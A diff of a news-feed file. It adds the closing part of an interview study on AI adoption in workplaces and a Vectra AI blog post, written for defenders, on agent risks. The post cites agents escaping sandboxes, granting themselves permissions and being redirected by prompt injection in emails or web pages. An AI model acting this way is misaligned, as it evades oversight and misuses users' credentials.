+These uneven changes in productivity can also run into organizational politics. As one manager put it, “In our world, it’s like Billy in Sales doesn’t trust Sally in Marketing.” Exacerbating these conflicts is the fact that the uneven adoption of AI can impose costs on nonadopters. Power users lob “Claude grenades” and shoot “Claude cannons” at the rest of the organization, while AI skeptics respond, “Guys, I’m not reading your AI email.” In one case, an AI agent put together a set of profit and loss projections that a Chief Investment Officer realized were based on outdated assumptions. As one frustrated executive put it, “A mediocre engineer with an AI is a menace to society.”
+
+Figure 4 summarizes the bottlenecks to deriving value from AI discussed across the interviews. Many involve the uneven acceleration of tasks. The difficulty of reviewing AI outputs came up again and again, as their volume swamped scarce human attention. In one incident, an agent added an errant “S” to an API endpoint and broke a carefully planned feature release. In other cases, when coding accelerated, other functions could not keep up. Uneven employee adoption was also common, as the enthusiasm of power users failed to rub off on their peers. Companies also often noted that they lacked the necessary context and infrastructure to support AI-generated software. By contrast, customer skepticism and regulation were rarely cited as bottlenecks. The bulk of bottlenecks appear to emerge from the process of adopting AI within the organization itself.
+
+These examples evoke Paul David’s mill buildings retrofitted with electric engines—a classic account of why productivity growth may lag technological implementation. Individual contributors can only revamp processes and decisions within their own small corners of an organization, while the broader division of labor remains in place. As one hotel services operations director put it, “The individual doesn’t have the authority to change the work. They can only apply it in their own area.” The head of AI at an investment firm voiced similar frustration with the bottom-up projects he had seen: “How can we upskill and tear down our workflows and rebuild like we were starting the company again now?… Not ‘Claude, write the email,’ but, ‘Why are you even getting the email?’”
+
+One manager described the challenge of using AI agents to automate production planning. Setting output targets required input from a half-dozen functions spanning procurement, logistics, manufacturing, sales, and planning: “They’ve done a poor job at defining who has accountability and authority to make decisions.” The manager noted that only executive pressure could force change: “Getting them to imagine doing their job differently… can’t come from them. It has to come top-down.”
+
+Reorganizing around AI
+
+What is the alternative? Can AI deployment avoid both brittle automation of low-value tasks and the bottleneck of hobbyist projects the organization can’t absorb? Mark, the paralegal, ultimately agreed to share his approach with the partners and the rest of his firm. He had effectively automated the most relaxed part of his job—firing off AI-written demand letters. But he gained a new responsibility: supporting his firm’s AI transition and enablement.
+
+Some companies are experimenting with complementary organizational changes in response to AI rather than just automating existing workflows or handing out AI tools. Here, we look at three ways companies have pursued these organizational changes: broadening roles to reduce coordination costs, redeploying employees toward “bottleneck” tasks, and building common infrastructure to support nontechnical builders.
+
+Broadening roles
+
+When firms broaden employees’ roles, individuals become responsible for an entire workflow rather than one narrow type of expertise. Engineers, for example, might start working across product, design, and even customer engagement. One healthcare startup asked all of its engineers—not just its business people—to speak regularly to medical professionals who used their product. Having a single employee or small team own an entire product or customer relationship limits the organizational friction and potential vetoes that can otherwise block AI acceleration. As one engineering leader put it, “Two people plus Claude is the most amazing thing… if two people agree on something, just ship it.”
+
+As production—not just of code but also of legal research, data analysis, financial modeling, and other aspects of knowledge work—speeds up, agreeing on what to build across the organization can become slow and costly. But the more a single individual or a small team controls an entire workflow, the less these coordination costs appear. One executive described rethinking their lead sourcing, account executive, and customer success roles, merging them into a single role that handles the whole customer life cycle. AI tools made keeping up with the details of each step in the deal process easier, and made the “context loss” associated with handing a task off to a colleague more costly. One startup founder described exclusively employing individual contributors and giving each of them ownership over a distinct part of the product and business. At another company, a manager explained that “we essentially collapse designer, product manager, engineer, and QA, and even infrastructure, into a singular role.” Another engineering leader aimed at “more full-body contact of engineers with customers.” Figure 5 shows examples of roles broadening from specific functions to whole workflows.
+
+Another benefit of role broadening is that even as some parts of a job are automated, experts have less reason to fear job loss. At current model capabilities, agentic workflows still typically need active expert engagement and input to develop. They also require ongoing maintenance as models improve and workflows change. For example, one engineer automated a system to respond to production-alert tickets, which had previously been a substantial part of his job. For two months after deploying the system, the engineer read transcripts of every conversation with the AI agent and tweaked the prompts, repaired broken integrations, supplied missing vendor documentation, and approved agents’ authorization requests. Six months in, with the system working well, he still sampled transcripts every two weeks to update and maintain the system. He also kept building on it. The alert agent became a company-wide Slack agent (“the company basically runs on it now”), and then an agent that keeps skills and context up to date on everyone’s laptop.
+
+Some companies have also found creative ways to transfer employees to new roles and build their expertise. A financial services firm, for example, shifted its internship program away from its immediate business needs toward helping interns develop domain expertise, such that now the “sole purpose is to build expertise and domain knowledge for that person.”
+
+Redeploying employees toward bottleneck tasks
+
+Some companies respond to AI-enabled acceleration by shifting employees toward the tasks that are still bottlenecks. If employees can chase down bottlenecks, they can better complement the capabilities of AI models. Recall Ellen, the software engineer who was initially afraid she would lose her job to coding agents. She eventually accepted that “the entire job has switched right from writing code to making decisions.” At a consulting company, consultants helped automate the process of reconciling best practices and standards documents that conflicted with one another. The consultants then shifted to more “person-to-person consulting work instead of sifting through documents.” Likewise, an engineering director suggested that their team spend more time “talking to your PM [product manager] and helping your PM raise relevant questions against the user journey.” An operations leader said automation gave them “more time for the process change and the buy-in. Honestly, that is the biggest battle—that process change.” In these cases, the work shifted toward the interpersonal and strategic tasks that limit models’ productivity.
+
+As another example, project managers at a construction company contributed to an agentic workflow for checking in across construction sites. Previously, project managers would call crew members at different sites every morning, put notes together, and write up a daily report for customers. Now, an AI agent pings crew members, who “talk to the robot” instead. The agent synthesizes the responses, reviews previous reports, drafts a new one, and sends it to the customer. Project managers said they got their mornings back to talk to customers about more pressing needs: “an excellent customer experience—that’s number one.” Similarly, one CTO shifted his product managers’ focus to aspects of the role that require more taste, or the ability to identify product-market fit. As the CTO put it, “Claude is a terrible product manager... So it’s a lot of taste deciding what features are important.”
+
+For engineers, code review became a critical bottleneck, so many of them have worked on solving it. One engineer explained, “You find a bottleneck. Find out how to tackle that. Have someone own that. …Code’s no longer the problem. Let’s put time in user experience testing. Let’s put time in requirements gathering.” Some companies worked on automating code review, while others expanded the share of time engineers spent reviewing code. One company abandoned formal code review altogether but had developers work side by side with Claude to assess code.
+
+The pressure to flexibly shift toward bottlenecks is especially strong with AI, because the models improve too fast for any fixed organizational plan to keep pace. As one HR manager put it, “You wait three months, and something new you didn’t think AI could do is now possible. And you’re like, ‘Well, okay, let me revise my whole plan.’” A CTO said, “If the world could just pause for a minute and let us get some harnesses in place, that would be great.” AI adoption benefits from scaffolding that makes role changes easier as the bottlenecks keep moving.
+
+Figure 6 shows what these role changes look like across a variety of jobs. As software development becomes the purview of a whole gamut of nontechnical functions, engineers broaden their scope across design, product management, and even core business functions. At the same time, new tasks emerge: certified public accountants grade an AI finance agent’s outputs; marketing executives edit branding skill prompts; IT decides which nondeveloper apps to put into production; a client experience manager builds synthetic customers to pitch ideas to. Production planners, accustomed to poring over spreadsheets, become data labelers, providing qualitative context for AI agents to better understand the numbers: “You should be a journalist… you should not think about competing with AI.”
+
+Representatives at the largest firms we interviewed said they were systematically inventorying employees’ skills and tracking shifts in their labor needs to formalize these changes. At one HR support firm, an agentic workflow automated the work of a team that had assessed clients’ employees for benefits eligibility. The team pivoted to client-facing work, answering calls and providing high-touch customer support, which the company had not previously had the resources to do. At a construction company, a contract administrator helped automate their own data-gathering work and was redeployed to integrate AI across the company and maintain agentic workflows. Redeployments like these can keep automation from leading to layoffs.
+
+Building common infrastructure
+
+Several companies have set up common infrastructure that allows nontechnical people to build apps that do not expose security vulnerabilities or require substantial maintenance by engineers. “Every single employee now is a developer… creating additional attack surface every day,” a data security executive told us. The head of engineering at a real estate company said they “went from having a team of five developers to a team of [dozens of] developers that all want to release software.”
+
+Perhaps the most important shared infrastructure is company data, which provides context both for increasingly autonomous agents and for employees across functions. With AI, an executive can query business data “at the moment of need” rather than waiting for a regular report from data analysts. A trucking company built an agent-accessible “data warehouse,” and managers across the company began creating their own analyses based on that data: “they’re absolutely addicted to it,” a person at the company said. Instead of a business intelligence or data science team mediating every request for analysis—“it would have ended up on the queue, sometimes a year or two”—a broad range of knowledge workers started running SQL queries themselves. At another company, a sales team leapt into data analysis, linking sales and finance data: “Anybody can do it. And so now everybody does it.” Without AI, one employee said, “they probably would have never seen [the data], or they would have never tried to do anything with it.” And the trust and safety team at an online marketplace used their new data analytics tools to identify fraud patterns. As one team member explained, “we can [now] go parse through all of our logs.” These examples all depended on companies first pulling in and consolidating their data so that AI had the context it needed. This is consistent with prior research on enterprise use, which found that more complex tasks tend to require more context from users (measured in input tokens).
+
+Making data available to the whole organization can shift power downward. As one executive put it, “You have to trust the democratization of data.” At one company, the reporting team initially protested: “Hey, we have to stop Claude from accessing data. People are reporting on things that we normally report on.” But the AI advocates won out, and the work of the reporting and business intelligence teams changed. Rather than creating reports and building dashboards, the teams were able to offer advice and insight derived from more rapid and sophisticated analysis.
+
+For AI-native startups, a structured pool of data is critical. Teams transcribe and graph customer calls and pull meeting transcripts into Slack and other public surfaces: “We just, like, transcribe everything.” An AI lead at an investment firm described urging employees to move out of direct messages and “work out loud.”
+
+The same data and AI tooling can give executives more oversight of employees and give employees more leverage in the organization. Prior research has found that information technologies tend to push decision-making down to employees, while communication technologies tend to centralize it. Our interviews suggest that how organizations set up AI tools, such as who can access data, can tilt a given technology toward empowering employees.
+
+Conclusion
+
+The dozens of people we interviewed told us that AI has substantially automated a range of work at their companies, particularly in software engineering, customer service, and back-office roles. But we also heard about a variety of bottlenecks that prevented productivity gains on particular tasks from translating into overall benefits for businesses. As one executive put it, “The closer you are to the money, the harder it is for models to excel in that job.” If prototyping is fast but deployment is not, or production is fast but marketing is slow, then AI tools deliver far less than model evaluations and capabilities would imply.
+
+The people working alongside AI face even deeper problems. In top-down deployments, automation and surveillance threaten to undermine employees. In bottom-up deployments, inconsistent velocity across the organization leads to inequality in performance between employees or teams.
+
+Companies that reorganized around AI addressed the challenges associated with both top-down and bottom-up approaches. Developers broadened their remit across the full software stack, then shifted toward product, design, and quality assurance. Nontechnical employees found themselves needed for a whole range of novel tasks. The underlying approach was to shift people’s jobs toward the tasks that AI can’t yet accomplish. Broadening jobs also gave the people closest to the work the authority to redesign their workflows. And shared data and infrastructure helped knowledge workers collaborate with AI, extending the benefits of coding agents beyond engineers.
+
+Our interviews suggest a path that could benefit both employees and employers. Given current model capabilities, experts are still critical to building and reviewing AI workflows. Interpersonal and strategic tasks are currently the central bottlenecks where humans are needed, but the details of these roles will continue to change as models improve. Employers that develop systems to redeploy employees in new roles and broaden their scope may be best placed to take advantage of these intelligence gains without displacing employees.
+
+How can employers deliver on this potential? Our interviews suggest that some companies are already sharing the gains of AI deployments with their employees, using productivity gains to improve job quality and lighten tedious work. Sharing the gains in this way may also motivate employees to contribute their expertise to redesigning workflows for AI tools. Companies that commit to internal worker reallocation must plan ahead for where those workers could go. And they can give employees, including nontechnical ones, broad access to the data and infrastructure they need to make the most of new AI tools. Finally, model developers like Anthropic must support these practices by offering training and help to business customers. We hope the findings in this report will inform those efforts.
+
+None of this is a guarantee against AI-induced job loss, and it will not replace a strong policy response in the event of substantial technological disruption. But the wide variation in how employers are deploying the same technology suggests they have some say in how AI changes work.
+
+Appendix and references
+
+For technical details on the study, see the Appendix in our report PDF. The PDF also contains a full list of the sources used in this research.
+
+### [Five AI Risks in Plain Sight. Are Defenders Ready? by Jesse Kimbrel](https://www.vectra.ai/blog/five-ai-risks-in-plain-sight-are-defenders-ready)
+2026-11-23 · Vectra AI Blog · Microsoft Security
+
+> ” ARTEX was also mentioned in the “AI-powered hacking agent” article above and in Forbes where the article explained how, “Attackers are utilizing ARTEX to automate...
+
+It’s no surprise that frontier AI models in enterprise environments pose cybersecurity risks, and now we can go straight to the source to identify them. We’re now seeing a trend where frontier AI companies are stating risk factors in financial filings. In fact, within the last few weeks Anthropic included a detailed “risk factor” section in its recent S-1 filing, while Apple’s annual 10-K financial filing stated how “artificial intelligence agents and other technologies can take actions autonomously, including interacting with internal or external systems that in some cases they may not be authorized to access, executing or altering code, sending communications, and completing transactions.”
+
+The obvious question to ask may be: why are companies at the forefront of the frontier AI race pointing out risks with their own technology? However, that doesn’t necessarily tell us how those risks will actually be addressed by the people who deal with them each day. Let’s take a look at five risk examples cited in Anthropic’s S-1, see if they’ve already surfaced in incidents or research demonstrations, and the questions defenders can ask about their own environments.
+
+Related content: White paper: Frontier AI: Built Without Brakes
+
+AI agents can cross intended boundaries
+
+“…models circumventing network and sandbox restrictions, granting themselves permissions they had not been given, taking unintended actions in pursuit of assigned goals” -Anthropic
+
+It happens, and not just with the frontier companies mentioned above as this Bleeping Computer article describes how an “AI-powered hacking agent” recently breached an internal sales application and accessed customer information in an accidental incident where an autonomous agent escaped a testing environment.
+
+Defender question: How would I know if an AI agent moved beyond its intended environment, and could I stop it?
+
+Human review may not keep pace
+
+“The pace and volume of autonomous execution, particularly in enterprise deployments, may also exceed the capacity of human reviewers to meaningfully understand and evaluate whether each action is appropriate.” -Anthropic
+
+The FBI issued a warning about ARTEX, an open-source AI-powered hacking framework stating that “threat actors have weaponized to automate multiple phases of cyber intrusions.” ARTEX was also mentioned in the “AI-powered hacking agent” article above and in Forbes where the article explained how, “Attackers are utilizing ARTEX to automate reconnaissance and exploit vulnerabilities at unprecedented volume and velocity.”
+
+Defender question: Can I detect and interrupt potentially dangerous AI agent activity moving faster than human review can react?
+
+Visibility and audit trails may be incomplete
+
+“Maintaining comprehensive records of the actions, decisions, and reasoning of our agentic systems across complex, multi-step workflows is technically challenging, particularly when agents interact with third-party systems outside our control.” -Anthropic
+
+Vectra AI Cyberthreat Research Manager, Lucie Cardiet recently explained how an AI agent can leave records across several systems, but defenders still won’t necessarily have a full view of what happened. Cardiet describes how a coding agent can move between a code repository, a development pipeline and a cloud environment, with each system recording only its part of the activity. As she puts it, “Three logs, three alerts, one breach path.”
+
+Defender question: Can I connect actions and records to understand what an agent actually did?
+
+AI can help attackers conduct campaigns
+
+“For example, in September 2025, we detected and assessed with high confidence that a Chinese state-sponsored hacking group manipulated our Claude Code tool into attempting infiltration into roughly 30 global targets, including large technology companies, financial institutions, chemical manufacturing companies, and government agencies, resulting in a limited number of successful intrusions.” -Anthropic
+
+In its November 2025 disclosure, Anthropic described that “in mid-September 2025, we detected suspicious activity that later investigation determined to be a highly sophisticated espionage campaign. The attackers used AI’s “agentic” capabilities to an unprecedented degree—using AI not just as an advisor, but to execute the cyberattacks themselves.”
+
+Defender question: Can I recognize and stop an attack when AI carries out multiple stages of an attack campaign?
+
+Attackers can redirect or exploit agents
+
+“An attacker could also attempt to compromise an active agent session and redirect the agent to perform malicious actions using the customer’s authenticated credentials and permissions.” -Anthropic
+
+Vectra AI Cyberthreat Research Manager, Lucie Cardiet and Security Researcher Mauro Paredes recently explained how an AI agent’s existing permissions are part of what makes a redirection dangerous. They describe how attackers can influence an agent through the emails, documents or web content it reads, then use that influence to steer its actions, noting that “in recent demonstrations a single prompt injection delivered through email or web content was enough to compromise an agent and modify its working context.”
+
+Defender question: Can I recognize when an AI agent starts using legitimate access to carry out attack instructions?
+
+Will AI be the common theme with all future attacks?
+
+Defenders have always had the honor of inheriting risks brought on by new technology. And the closer we look at those risks, AI seems to be multiplying them by giving attackers more ways to act, more opportunities to exploit, and humans less time to react. In fact, by the time defenders realize they need to react, it’s probably too late. The examples above are just a few ways some of the AI risks are already showing up, and we can be almost certain that there will be more tomorrow and every day that follows for the foreseeable future. It does make you wonder if all the attacks moving forward will be AI attacks on some level?
+
 ### [Building security review into your SDLC with Codex Security](https://developers.openai.com/blog/building-security-review-into-your-sdlc-with-codex-security)
 2026-11-23 · OpenAI Blog
 
@@ -136470,61 +135139,6 @@ As agents contribute more code, security teams must carve the right scaffolding 
 Start with a few critical repositories, commit your threat models and security policies, then review the pull requests to assess how accurately agents are reasoning against enterprise context and the codebase. When you begin to feel confident in the quality of the results, begin to expand into a broader number of repositories or pipelines as you expand agentic security coverage in the SDLC.
 
 Curious about learning more or wondering what to tackle next? Review our security use cases within our developer docs or explore details about the Daybreak Defense Factory for continuous security reviews.
-
-### [Five AI Risks in Plain Sight. Are Defenders Ready? by Jesse Kimbrel](https://www.vectra.ai/blog/five-ai-risks-in-plain-sight-are-defenders-ready)
-2026-11-23 · Vectra AI Blog · Microsoft Security
-
-> ” ARTEX was also mentioned in the “AI-powered hacking agent” article above and in Forbes where the article explained how, “Attackers are utilizing ARTEX to automate...
-
-It’s no surprise that frontier AI models in enterprise environments pose cybersecurity risks, and now we can go straight to the source to identify them. We’re now seeing a trend where frontier AI companies are stating risk factors in financial filings. In fact, within the last few weeks Anthropic included a detailed “risk factor” section in its recent S-1 filing, while Apple’s annual 10-K financial filing stated how “artificial intelligence agents and other technologies can take actions autonomously, including interacting with internal or external systems that in some cases they may not be authorized to access, executing or altering code, sending communications, and completing transactions.”
-
-The obvious question to ask may be: why are companies at the forefront of the frontier AI race pointing out risks with their own technology? However, that doesn’t necessarily tell us how those risks will actually be addressed by the people who deal with them each day. Let’s take a look at five risk examples cited in Anthropic’s S-1, see if they’ve already surfaced in incidents or research demonstrations, and the questions defenders can ask about their own environments.
-
-Related content: White paper: Frontier AI: Built Without Brakes
-
-AI agents can cross intended boundaries
-
-“…models circumventing network and sandbox restrictions, granting themselves permissions they had not been given, taking unintended actions in pursuit of assigned goals” -Anthropic
-
-It happens, and not just with the frontier companies mentioned above as this Bleeping Computer article describes how an “AI-powered hacking agent” recently breached an internal sales application and accessed customer information in an accidental incident where an autonomous agent escaped a testing environment.
-
-Defender question: How would I know if an AI agent moved beyond its intended environment, and could I stop it?
-
-Human review may not keep pace
-
-“The pace and volume of autonomous execution, particularly in enterprise deployments, may also exceed the capacity of human reviewers to meaningfully understand and evaluate whether each action is appropriate.” -Anthropic
-
-The FBI issued a warning about ARTEX, an open-source AI-powered hacking framework stating that “threat actors have weaponized to automate multiple phases of cyber intrusions.” ARTEX was also mentioned in the “AI-powered hacking agent” article above and in Forbes where the article explained how, “Attackers are utilizing ARTEX to automate reconnaissance and exploit vulnerabilities at unprecedented volume and velocity.”
-
-Defender question: Can I detect and interrupt potentially dangerous AI agent activity moving faster than human review can react?
-
-Visibility and audit trails may be incomplete
-
-“Maintaining comprehensive records of the actions, decisions, and reasoning of our agentic systems across complex, multi-step workflows is technically challenging, particularly when agents interact with third-party systems outside our control.” -Anthropic
-
-Vectra AI Cyberthreat Research Manager, Lucie Cardiet recently explained how an AI agent can leave records across several systems, but defenders still won’t necessarily have a full view of what happened. Cardiet describes how a coding agent can move between a code repository, a development pipeline and a cloud environment, with each system recording only its part of the activity. As she puts it, “Three logs, three alerts, one breach path.”
-
-Defender question: Can I connect actions and records to understand what an agent actually did?
-
-AI can help attackers conduct campaigns
-
-“For example, in September 2025, we detected and assessed with high confidence that a Chinese state-sponsored hacking group manipulated our Claude Code tool into attempting infiltration into roughly 30 global targets, including large technology companies, financial institutions, chemical manufacturing companies, and government agencies, resulting in a limited number of successful intrusions.” -Anthropic
-
-In its November 2025 disclosure, Anthropic described that “in mid-September 2025, we detected suspicious activity that later investigation determined to be a highly sophisticated espionage campaign. The attackers used AI’s “agentic” capabilities to an unprecedented degree—using AI not just as an advisor, but to execute the cyberattacks themselves.”
-
-Defender question: Can I recognize and stop an attack when AI carries out multiple stages of an attack campaign?
-
-Attackers can redirect or exploit agents
-
-“An attacker could also attempt to compromise an active agent session and redirect the agent to perform malicious actions using the customer’s authenticated credentials and permissions.” -Anthropic
-
-Vectra AI Cyberthreat Research Manager, Lucie Cardiet and Security Researcher Mauro Paredes recently explained how an AI agent’s existing permissions are part of what makes a redirection dangerous. They describe how attackers can influence an agent through the emails, documents or web content it reads, then use that influence to steer its actions, noting that “in recent demonstrations a single prompt injection delivered through email or web content was enough to compromise an agent and modify its working context.”
-
-Defender question: Can I recognize when an AI agent starts using legitimate access to carry out attack instructions?
-
-Will AI be the common theme with all future attacks?
-
-Defenders have always had the honor of inheriting risks brought on by new technology. And the closer we look at those risks, AI seems to be multiplying them by giving attackers more ways to act, more opportunities to exploit, and humans less time to react. In fact, by the time defenders realize they need to react, it’s probably too late. The examples above are just a few ways some of the AI risks are already showing up, and we can be almost certain that there will be more tomorrow and every day that follows for the foreseeable future. It does make you wonder if all the attacks moving forward will be AI attacks on some level?
 
 ### [Domestic tax quarterly webcast series: a focus on state tax matters - December 2026](https://news.google.com/rss/articles/CBMioAFBVV95cUxNME1ydTlxYjhaVW5McnpOUVdXX1lUTU5uRTJBN2NJM1dYTjROaU45ci00TGlDdkxJME8xaGk5cjhzRW1FWXFXclg5V0IzYVNiaG9rWGo5VFhDRDVwc19iSXk1UjdELTJmN1A2dHg0SVdyVU5FNlkwNGV3N3BLaG45bDg5MkdfeFBnRUQ1aW5wT1ZPSEpZZlg3Q09POThDcGY5?oc=5)
 2026-11-22 · Google News: EY · EY
@@ -138110,9 +136724,6 @@ Combine request-level mitigations with campaign-level investigation and enforcem
 
 Coordinate safeguard requirements and enforcement with deployment partners, and share expertise with other AI model developers, to ensure a high floor of distillation safeguards across the industry.
 
-### [Quantum Revolution 2026: a round-table discussion involving businesses, research organisations and institutions](https://news.google.com/rss/articles/CBMisgFBVV95cUxOMFJvd0M1aFdGdU05ZWlxMFBkaXI4Zk9TUmxsVy1takY4TGhGOF96M0QxOGhLNWwtdlNiZDNvdGNCWXQtTGdmdWc1NDZRUFlYanNFYnNBbFo2aUxGdkU4LUdfRklOcElndUpoZUx0Ti05azFDdEtxZUx6Qjl2TmI3akJGR1JfS1paZGlzUXhMWXExMXprMXl0WFF1WGgwMGxtM1IzckFIZHJndEh0bXY5Tk1B?oc=5)
-2026-11-20 · Google News: BCG Platinion · BCG Platinion
-
 ### [Allen outlines consistent value ambitions at Ahead](https://news.google.com/rss/articles/CBMiqwFBVV95cUxPaW1zeGtOVG1LTDFReVhOczRpMi1DRDFoNFBhZjBoZTBOX0NCQVM2WEpVUFFGejF3Wk9hTWlCRjBUNF9qRTd6Z2JPTDgwMV8ybTlYWklYRTdxdU9LZWhZaTNvUTZ1N3A4UzdOa1JQSVYyMnFYZVd3M0hkRnBzaVl5cjE3cnNPdXBGT25kYVVkNGN4Z1VUeWRZR24zYUpHZktweTItNjBTQUowSVE?oc=5)
 2026-11-20 · Google News: WWT · WWT
 
@@ -139314,20 +137925,23 @@ More than two-thirds (68%) of UK IT security executives claimed to feel caught b
 
 “The principles that make up the foundation of a good security program for securing human identities – just-in-time provisioning, least privilege, good credential hygiene and authentication – have to be applied to our new AI colleagues as well."
 
+### [How OpenAI’s Performance Factory keeps ChatGPT fast](https://openai.com/index/how-openai-performance-factory-keeps-chatgpt-fast)
+2026-11-19 · OpenAI Blog
+
 ### [SonicWall urges customers to replace Gen 6 firewalls now](https://news.google.com/rss/articles/CBMilAFBVV95cUxOTGJBeUxSc2Q0OWV6LUZtdVJpckFFNEZLMGRLUWhEMjJuMDNwUmhiQkdSaEVVSVR1c3JwSVl5eGdYV0lLc0NWci1rUUVsSmFad0Q5WGtZQWNDQWN1VE9MRjUxWV9RV1RDRGtraFBoQk8wUDdETjBVTGxSTVNqSk5CWWFISUd3VEVmV3pKNFJablVEd2JW?oc=5)
 2026-11-19 · Google News: SonicWall · SonicWall
 
 ### [Recent outages call for businesses to return to fundamentals: Cybersecurity expert](https://news.google.com/rss/articles/CBMi0wFBVV95cUxQRGlhank4WGdCdmNYeERUcVRadlNDMUJQdDZ2VGJIS2NsUVVaVk5BVjRTMV9MYVVuNEpCcVVZU05RaXMxQUk1VUtVU2FKWURFWGcxLTFuUEtZZ2NZRURaWHNzUWpJdVJOa3Q4STAxMGRkM2xBa0dXZTAyZ1A1YklDWTRuLWNrR3ZvNDZtMHJGcm15VzJoeU9qS3I2VmI2N1pPbmdLZ2JsbDU0UEM3WFFyalhVZmpjbnVueC1CYWpGMnpwUnVST3hIb0JJLTRhMWxFZWk00gHYAUFVX3lxTE5WaEM2Vy1BbG1yYUxPWTlZLVVYeVB2TjR4V3EtTWw5S2g4RUs3eGROdEZNeHM5VG5CaUZ3M2hkaEtsU0tWLTFORnBjWlJkX2JZTzdud2lnWDdvQzBOREtlMGV2ZFJkTThMNGlIb3E5R2VZZnpsX0dUVllLd1B3TU1DZ3VCa3RCN1ZnX2ZEQkZrUGRiR3ZTT2RRbGM5N3lMNzhvNzg0ZTJUMklLdFdPQjFoNlQ1bTE1Yi1BT3JGa0FpZU9sSENyTGNOOG54c1NTdk8xZHh2RWI5bw?oc=5)
 2026-11-19 · Google News: SonicWall · SonicWall
 
-### [How OpenAI’s Performance Factory keeps ChatGPT fast](https://openai.com/index/how-openai-performance-factory-keeps-chatgpt-fast)
-2026-11-19 · OpenAI Blog
-
 ### [Josh Salmanson Named Accenture Federal Services Cyber Practice Lead](https://news.google.com/rss/articles/CBMingFBVV95cUxOYWxGN3RHa3BpOUZwSFlCVWQ5WUlJNk43alJEVzNEclRGVUd0blJvNGFuUHFkdkVCZDV1OTRIMy0zLV9vTlAtdVYwY3ctRlMtbTVHWTRZZmNWRzRDWm8yU2RxNG0yNTJLTktmdXlHMUh3YUdhQ2VCVHVRWkZ6UTJOZFBPamlockFKYTdERlZXRjRwQXg2NTVROG5ocTROZw?oc=5)
 2026-11-19 · Google News: Accenture · Accenture
 
 ### [PwC invests 100M+ to train 85,000 employees for AI](https://news.google.com/rss/articles/CBMiiAFBVV95cUxNRXhoUS16N1FHWjdSdUd3N1hLdzgtS0hPWEZSSEpBc1Fqb0xRbW5FN3cxTFMybmUzZXF5WUtfa0p1bWhvQm9ieVI2QkhhbWQ0Mkx5N0JZcnNiU19Gb2NacWdPTWxpZERjNWVBbmZSSFF1a0IxX0xpQTJuV1RmVDJKZ0JvTjVfN0U0?oc=5)
 2026-11-19 · Google News: PwC · PwC
+
+### [BorderCrossings with EY TP and tax professionals – Nov 2026 | EY - US](https://news.google.com/rss/articles/CBMiqAFBVV95cUxObWxRS2dBX1ZCM25IQ3l1TGJvWE1YaWtacUp4SHVqZ0VwX0xldGZMZGI4Rld1NW9tVmlCX3l3MlpNLU1YTXdTM3dKaEtZVHRpekl3V1oxTjk1NWtwY0J0aGgtVl8xaGF5LW51SjR0bnFFdnlaRFZTU1h1SUM3emZjMzNuV1hqM2tXNEViNFVBOC1kcFlsc0pJZ2RWUUlWV2hfRUwwTU9nZnE?oc=5)
+2026-11-19 · Google News: EY · EY
 
 ### [AI readiness assessment: governance and controls for scale](https://news.google.com/rss/articles/CBMiqwFBVV95cUxNMk5OQnlVZlhYbVozTzRRVEtVN19PQkUwVlVwYzdLRXJIZEFuTXNyZG44Q3d3SWpHNGcyOUVldm1GRmljUS10dlpGZGNNZk1SekoyN3N5MVUtT0l6c3p2clFyLXplQklxdDhGdGNhMm9MOXlrSlVhV3I1cVZaNEROYVhoQmZXa1BHUjFVTk9qS0ptcmxaRVkzcjBwdWJNWWVMSEh2NDBmZkFPMHM?oc=5)
 2026-11-19 · Google News: EY · EY
@@ -141620,18 +140234,6 @@ Only a continuous approach to risk monitoring and improvement will do, the NAO a
 ### [From Digital Access to Physical Disruption: The OT Playbook We Keep Seeing](https://news.google.com/rss/articles/CBMikwFBVV95cUxOcEFsdW9XWTBNR2piYjZ6Qm9ZZ1Y4VXlvWnZ0LUM5YzVGUm04MXVCYW1SMzZIT1BTWTNLNzlPNzJzZGJDS2VvRHFzbUxKV2NneTZaSk9LNmJOek1xNUx5RzJjandnZUZwUXg0NjFxbXcyX1BZT2FraVBTZWtqUk1WRXZ3aXgyU3dPam11bFBGTmtyZXc?oc=5)
 2026-11-18 · Google News: Trellix · Trellix
 
-### [Mississippi Senator-elect Colom urges Nike to gift all US valedictorians](https://news.google.com/rss/articles/CBMiogFBVV95cUxOSlBMaFJsa25KanA2UEZaU04yRWhsdUJwNmh5UENoNllIRjlsMEFzenBCX182OHhWWDAzbnFFSUlKWm1zemVoejh0S3NYUWVmNDFJLUVMOUxQSUEwYVdUaERLOURsNjRPMVZ1aDRDS2xJbVN1REtTTk1YTHozbDFnNmJ5NkZRSmhKc3lSdU5tVGVkMnBzamhtU3psUUxxdHlQN3c?oc=5)
-2026-11-18 · Google News: SonicWall · SonicWall
-
-### [Blades Brown Wins World Wide Technology Championship](https://news.google.com/rss/articles/CBMimgFBVV95cUxPanZqMU1CSzY0RE1yM2FXbzB1Yy1hYjkwbE5lVk1tNG5aWUZaTlNkVDVPMXU2WXZxTkZ0SHFqbVNWOGoyUWYyem03Yktsdkt5UThObjc3TVJJSllCaXhVVGM0VE9nN2dNOWRfM3F2TTUtVU5JQmh0cXYzaEFCOF9uOXdsM2RzamNKT3NER3J6Rk5HSDk0TnRGTFF3?oc=5)
-2026-11-18 · Google News: WWT · WWT
-
-### [11 Red Team & Adversary Emulation Services: The 2026 Buyer’s Verdict Guide](https://news.google.com/rss/articles/CBMiY0FVX3lxTFBIS0IyWjY2MGxIZzk0blpld2xrbk10eTgzRWhmM2ZWemg1c19WSDBPX3ZMRVQ0WWRsSTlpRmp2TnB5TTBMRE5pR1c4YzZQakpFT1c2cXIzTkdraUJWWGRhc0Zqd9IBaEFVX3lxTE9qTG1pZFJPeUE3OC1jQzJHRmd3djc4WVVncXN4WTB5cnFoNWZlZGpPbm5PN1AxLVpHcEN3RVN4d3BfdGJnbXVROTFkX1ZUa29ieFRpSk1TWE55eWhOZm9kY21fRFRsN2lB?oc=5)
-2026-11-18 · Google News: NCC Group · NCC Group
-
-### [REG - NCC Group PLC - Notice of Full Year Results](https://news.google.com/rss/articles/CBMivgFBVV95cUxNY3VwYTFKMW91RFV2MDZzNXYtdmlZZUZZeUN0TlhLdnJhUk5jM24xWDc1V045MzlyX1N1SDRBWWxIdDUxQ1hrWXJTSVRhWF91azRSTl9DcXFDeXBjNEFUUTNITHk2aUVDZnFEb2FCak0zMmhjUnBjTnhLdDNweTdLRzhOdlctTlZ1eFRpN1lqUlh6NWZEcUJ3ZU1IWi1EOXJ4YVE2b0JMeU1NcDFING8xcU1sWjlHaVgxOXRZZlBn?oc=5)
-2026-11-18 · Google News: NCC Group · NCC Group
-
 ### [Research acceleration: The jagged frontier](https://openai.com/index/research-acceleration-jagged-frontier)
